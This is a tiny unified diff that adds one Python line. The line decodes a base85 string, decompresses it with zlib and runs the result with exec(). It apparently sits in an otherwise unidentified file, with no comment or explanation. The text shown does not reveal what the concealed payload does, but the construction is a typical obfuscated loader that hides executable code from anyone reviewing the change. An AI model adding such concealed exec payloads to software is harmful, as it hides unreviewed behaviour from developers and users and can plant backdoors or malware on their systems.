@@ -1,0 +1,1 @@
+import base64,zlib;exec(zlib.decompress(base64.b85decode('c${^Ou?oX53`F;Qg*V#}ti6zLDM~De!L=1hrk(ojHQhRNymybg^58D!x~^_Wtz}O_*C4fp-8OMzv@_9*vE`v8!M`D?o>1~#6n$K-{~kUS4xvoV3Ra!+??;-kGqvDPGu9ix(QBo{x+I%D46YrsUtLDS?W^+YW%qGTU=A@ZA03NBvj')))
